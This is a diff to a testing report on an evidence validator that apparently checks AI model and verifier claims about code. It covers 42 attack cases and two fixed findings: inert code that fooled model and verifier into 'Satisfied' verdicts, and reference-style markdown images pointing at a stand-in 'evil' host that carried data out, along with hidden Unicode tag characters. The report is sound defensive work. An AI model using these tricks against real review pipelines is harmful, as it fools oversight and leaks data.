@@ -18,7 +18,7 @@ Total: **42 attack cases** (the proposal asks for at least 20), plus the origina
 
 ## Real findings from this testing (both fixed in this branch)
 
-1. **Inert evidence was accepted.** Before the change, all 6 "real but inert code" attacks returned **Satisfied** when model and verifier were both fooled, because the validator only checked that a cited line holds *some* logic. `evidence.inert_reason()` now rejects dead branches, unreachable code, guards that do nothing, never-true guards and functions nothing references. It applies to Satisfied claims only, in `decide()` and in `enforce()`. It can only turn Satisfied into Insufficient Evidence. The decision flag moves from `decided:v1` to `decided:v2`.
+1. **Inert evidence was accepted.** Before the change, all 6 "real but inert code" attacks returned **Satisfied** when model and verifier were both fooled, because the validator only checked that a cited line holds *some* logic. `evidence.inert_reason()` now rejects dead branches, unreachable code, guards that do nothing, never-true guards and functions nothing references. It applies to Satisfied claims only, in `decide()` and in `enforce()`. It can only turn Satisfied into Insufficient Evidence. The decision flag moves from `decided:v1` to `decided:v2`. `INERT_EVIDENCE_CHECK=false` restores v1 exactly (tested), so the measured S run 1 can be completed and compared under the logic it was measured with.
 2. **`safe_text` let reference-style images through** (`![x][r]` with `[r]: https://evil/?q=...`), a data-exfiltration route into reports and PR comments, and let invisible Unicode tag characters through. Both fixed.
 
 ## Effect on measured results (read this before quoting numbers)
